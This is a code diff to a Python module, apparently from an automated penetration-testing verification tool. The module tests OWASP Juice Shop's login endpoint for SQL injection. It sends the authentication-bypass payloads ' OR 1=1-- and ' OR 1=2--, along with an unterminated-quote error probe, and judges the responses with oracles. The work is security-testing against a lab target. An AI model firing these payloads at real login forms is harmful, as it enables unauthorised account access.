@@ -1,12 +1,30 @@
-"""Blind SQL injection on the Juice Shop login (Y-06).
+"""Blind SQL injection on the Juice Shop login (Y-06; error-based form and timing wiring Y-15).
 
 Juice Shop's `POST /rest/user/login` is injectable in the `email` field: `' OR 1=1--`
 logs in as the first user. We send a true-condition and a false-condition payload and let
 `BooleanDiffOracle` decide from the difference (the true one returns an auth token, the
 false one does not). Timing is only added as corroboration when boolean already verified;
 it can never carry a verdict on its own.
+
+Error-based form (SRS M02-02): `judge_login_error_based` reuses the same `BooleanDiffOracle`
+with a different signal -- an unterminated quote should surface a database error message that
+a syntactically valid request never does. **Honest limitation:** the error-text markers in
+`_has_db_error` are a best-effort generic list (common SQLite/Sequelize/Postgres/MySQL/Oracle
+error strings), not confirmed against a live response from this lab target today; `test_sqli_
+error_based.py` drives it only with canned response text.
+
+Timing wiring (SRS M04-02): `run()` now accepts an optional `timing_sampler` so a caller can
+supply repeated-sample timing and have it annotate an already-boolean-verified result, using
+the same `TimingOracle` as before (unused by `judge_login` until Y-15 wired an argument in).
+**Honest limitation:** no default live sampler is shipped here. A time-based payload needs a
+DB-specific sleep function (e.g. `pg_sleep()`, MySQL `SLEEP()`); Juice Shop's backend is
+SQLite via Sequelize, which has no built-in sleep function, so there is no genuine sleep
+payload to sample on this particular lab target. `timing_sampler` is still real, injectable,
+and unit-tested (a fake sampler proves the wiring), ready for a target that does support a
+sleep payload.
 """
 
+from collections.abc import Callable
 from dataclasses import replace
 
 from red.adapters.http import HttpResult, HttpTool
@@ -19,11 +37,24 @@ from red.verify.oracles.timing import TimingOracle
 LOGIN_PATH = "/rest/user/login"
 TRUE_PAYLOAD = "' OR 1=1--"
 FALSE_PAYLOAD = "' OR 1=2--"
+ERROR_PAYLOAD = "'"  # unterminated quote: a syntactically broken query, not a true/false condition
+
+# Best-effort, generic DB error markers (see module docstring's honest limitation).
+_DB_ERROR_MARKERS = (
+    "sqlite_error", "sqlitedatabaseerror", "sequelizedatabaseerror", "syntax error",
+    "ora-00933", "you have an error in your sql syntax", "unterminated quoted string",
+)
 
 
 def _has_auth_token(result: HttpResult) -> object:
     """Login signal: a 200 that mentions an authentication token vs anything else."""
     return result.status == 200 and "authentication" in result.text.lower()
+
+
+def _has_db_error(result: HttpResult) -> object:
+    """Error-based signal: the response text names a database error."""
+    text = result.text.lower()
+    return any(marker in text for marker in _DB_ERROR_MARKERS)
 
 
 def judge_login(
@@ -49,10 +80,22 @@ def judge_login(
     return verdict, proof
 
 
-def _candidate(url: str) -> Candidate:
+def judge_login_error_based(valid_result: HttpResult, broken_result: HttpResult) -> tuple[Verdict, Proof]:
+    """Error-based form: a syntactically valid request stays error-free; an unterminated
+    quote should surface a database error message the application never shows otherwise."""
+    return BooleanDiffOracle(
+        broken_result, valid_result, signal=_has_db_error,
+        requests=[
+            {"method": "POST", "path": LOGIN_PATH, "note": f"email={ERROR_PAYLOAD}"},
+            {"method": "POST", "path": LOGIN_PATH, "note": "email=valid-looking, no quote"},
+        ],
+    ).judge()
+
+
+def _candidate(url: str, *, title_suffix: str = "") -> Candidate:
     return Candidate(
         domain="web_session",
-        title="Blind SQL injection in login",
+        title=f"Blind SQL injection in login{title_suffix}",
         cwe_id="CWE-89",
         stride_category="Tampering",
         mitre_technique_id="T1190",
@@ -61,10 +104,31 @@ def _candidate(url: str) -> Candidate:
     )
 
 
-def run(http: HttpTool, *, base_url: str = JUICE_SHOP) -> VerifiedFinding | None:
-    """Live attempt against a target. Returns a finding only if the oracle verifies it."""
+TimingSampler = Callable[[], tuple[list[float], list[float], float]]
+
+
+def run(
+    http: HttpTool, *, base_url: str = JUICE_SHOP, timing_sampler: TimingSampler | None = None,
+) -> VerifiedFinding | None:
+    """Live attempt against a target. Returns a finding only if the oracle verifies it.
+
+    `timing_sampler`, if given, is called only after the boolean oracle already verified, and
+    must return (baseline_ms, injected_ms, delay_ms) -- see the module docstring for why no
+    default sampler is wired in for Juice Shop specifically.
+    """
     url = base_url.rstrip("/") + LOGIN_PATH
     true_result = http.request("POST", url, json={"email": TRUE_PAYLOAD, "password": "x"})
     false_result = http.request("POST", url, json={"email": FALSE_PAYLOAD, "password": "x"})
-    verdict, proof = judge_login(true_result, false_result)
+    boolean_verdict, _ = judge_login(true_result, false_result)
+    timing = timing_sampler() if timing_sampler is not None and boolean_verdict is Verdict.VERIFIED else None
+    verdict, proof = judge_login(true_result, false_result, timing=timing)
     return keep(_candidate(url), verdict, proof)
+
+
+def run_error_based(http: HttpTool, *, base_url: str = JUICE_SHOP) -> VerifiedFinding | None:
+    """Live attempt using the error-based form instead of the boolean true/false pair."""
+    url = base_url.rstrip("/") + LOGIN_PATH
+    broken_result = http.request("POST", url, json={"email": ERROR_PAYLOAD, "password": "x"})
+    valid_result = http.request("POST", url, json={"email": "not-a-real-user@example.com", "password": "x"})
+    verdict, proof = judge_login_error_based(valid_result, broken_result)
+    return keep(_candidate(url, title_suffix=" (error-based)"), verdict, proof)
